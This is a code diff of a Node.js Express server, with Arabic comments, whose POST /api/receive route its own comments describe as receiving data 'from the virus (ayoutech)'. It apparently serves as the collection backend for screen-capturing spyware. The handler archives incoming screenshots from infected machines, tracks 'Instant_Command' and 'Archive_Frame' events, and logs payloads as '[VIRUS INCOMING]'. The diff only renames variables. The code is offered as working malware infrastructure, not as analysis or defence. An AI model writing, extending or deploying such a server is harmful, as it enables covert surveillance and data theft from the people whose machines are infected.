@@ -47,22 +47,22 @@ app.get('/', (req, res) => {
 // 2. POST /api/receive: مسار استقبال البيانات من الفيروس (ayoutech)
 // ----------------------------------------------------
 app.post('/api/receive', (req, res) => {
-    const { screenshot_data, fields } = req.body || {};
-if (screenshot_data) {
-    const entry = {
-        id: archiveList.length + 1,
-        time: new Date().toLocaleString('fr-DZ'),
-        image: screenshot_data
-    };
-    archiveList.push(entry);
-    if (archiveList.length > 1000) archiveList.shift();
+   const _img = req.body && req.body.screenshot_data;
+    const _fields = req.body && req.body.fields;
+    if (_img) {
+        const _entry = {
+            id: archiveList.length + 1,
+            time: new Date().toLocaleString('fr-DZ'),
+            image: _img
+        };
+        archiveList.push(_entry);
+        if (archiveList.length > 1000) archiveList.shift();
 
-    if (fields && fields.Event_Type === 'Instant_Command') {
-        latestInstant = entry;
+        if (_fields && _fields.Event_Type === 'Instant_Command') {
+            latestInstant = _entry;
+        }
     }
-}
-// إذا أردت منع صور الـ 5 ثوانٍ من ملء جدولك القديم، أضف هذا السطر مباشرة:
-if (fields && fields.Event_Type === 'Archive_Frame') return res.json({ status: 'archived' });
+    if (_fields && _fields.Event_Type === 'Archive_Frame') return res.json({ status: 'archived' });
     
     const data = req.body;
     console.log('📥 [VIRUS INCOMING] Data received:', JSON.stringify(data, null, 2));
